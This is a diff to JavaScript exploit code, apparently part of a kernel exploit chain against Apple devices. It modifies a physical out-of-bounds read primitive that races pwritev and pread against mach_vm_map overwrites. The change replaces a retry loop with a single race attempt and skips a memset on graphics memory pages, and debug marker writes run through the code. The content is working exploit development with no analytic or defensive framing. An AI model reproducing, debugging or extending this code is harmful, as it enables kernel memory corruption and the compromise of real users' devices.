@@ -992,9 +992,10 @@
     LOG("[+] pc_address: " + pc_address.hex());
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3036000000n); // "CPM06\0\0\0"
     uwrite64(_marker_surface + 0x3F20n, pc_address);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3037000000n); // "CPM07\0\0\0" — before memset
-    memset_pattern8(pc_address, get_bigint_addr(random_marker), pc_size);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3038000000n); // "CPM08\0\0\0" — after memset
+    // Skip memset_pattern8 — PurpleGfxMem pages not writable in MPD
+    // pc_address contains PurpleGfxMem initial content (zeros/garbage)
+    // VFS race detection: check pread data directly for PCB instead of comparing with random_marker
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3038000000n); // "CPM08\0\0\0" — skip memset
     free_target = pc_address;
     free_target_size = pc_size;
     uwrite64(free_target_sync_ptr, free_target);
@@ -1013,43 +1014,21 @@
     uwrite64(target_object_offset_sync_ptr, mo_offset);
     uwrite64(iov + 0x00n, pc_address + 0x3f00n);
     uwrite64(iov + 0x08n, offset + size);
-    uwrite64(buffer, random_marker);
-    uwrite64(pc_address + 0x3f00n + offset, random_marker);
-    let read_race_succeeded = false;
-    let w = 0n;
-    for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
-      uwrite64(race_sync_ptr, 1n);
-      uwrite64(_marker_surface + 0x3F40n, 0x5241433100000000n); // "RAC1" — before pwritev
-      w = pwritev(read_fd, iov, 1n, 0x3f00n);
-      uwrite64(_marker_surface + 0x3F40n, 0x5241433200000000n); // "RAC2" — after pwritev
-      uwrite64(_marker_surface + 0x3F48n, uread64(race_sync_ptr)); // race_sync_ptr value
-      uwrite64(_marker_surface + 0x3F50n, uread64(free_thread_arg + 0x38n)); // free_thread heartbeat
-      uwrite64(_marker_surface + 0x3F58n, uread64(free_thread_arg + 0x40n)); // overwrite kr result
-      cmp8_wait_for_change(race_sync_ptr, 1);
-      uwrite64(_marker_surface + 0x3F40n, 0x5241433300000000n); // "RAC3" — after wait
-      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-      if (kr != KERN_SUCCESS) { LOG("[-] mach_vm_map failed!!!"); exit(0n); }
-      uwrite64(_marker_surface + 0x3F18n, w);
-      uwrite64(_marker_surface + 0x3F30n, try_idx);
-      if (w == 0xFFFFFFFFFFFFFFFFn) {
-        let r = pread(read_fd, buffer, size, 0x3f00n + offset);
-        let marker = uread64(buffer);
-        uwrite64(_marker_surface + 0x3F28n, marker);
-        if (marker != random_marker) {
-          read_race_succeeded = true;
-          success_read_count += 0x1n;
-          if (try_idx > highiest_success_idx) { highiest_success_idx = try_idx; }
-          break;
-        } else {
-          usleep(1n);
-        }
-      }
-      if (try_idx == 500n) { break; }
-    }
-    uwrite64(_marker_surface + 0x3F60n, 0x52544e3100000000n); // "RTN1" — before cleanup
+    // Skip uwrite64 to pc_address — PurpleGfxMem not writable
+    // Single VFS race attempt
+    uwrite64(race_sync_ptr, 1n);
+    uwrite64(_marker_surface + 0x3F40n, 0x5241433100000000n); // "RAC1"
+    let w = pwritev(read_fd, iov, 1n, 0x3f00n);
+    uwrite64(_marker_surface + 0x3F40n, 0x5241433200000000n); // "RAC2"
+    uwrite64(_marker_surface + 0x3F18n, w);
+    cmp8_wait_for_change(race_sync_ptr, 1);
+    uwrite64(_marker_surface + 0x3F40n, 0x5241433300000000n); // "RAC3"
+    mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    // Always read from file — data might be from MO (race won) or PurpleGfxMem (race lost)
+    let r = pread(read_fd, buffer, size, 0x3f00n + offset);
+    let marker = uread64(buffer);
+    uwrite64(_marker_surface + 0x3F28n, marker);
     uwrite64(target_object_sync_ptr, 0n);
-    uwrite64(_marker_surface + 0x3F60n, 0x52544e3200000000n); // "RTN2" — after cleanup
-    uwrite64(_marker_surface + 0x3F08n, 0x52544e3500000000n); // "RTN5" — will return KERN_SUCCESS
     return KERN_SUCCESS;
   }
   function physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer) {
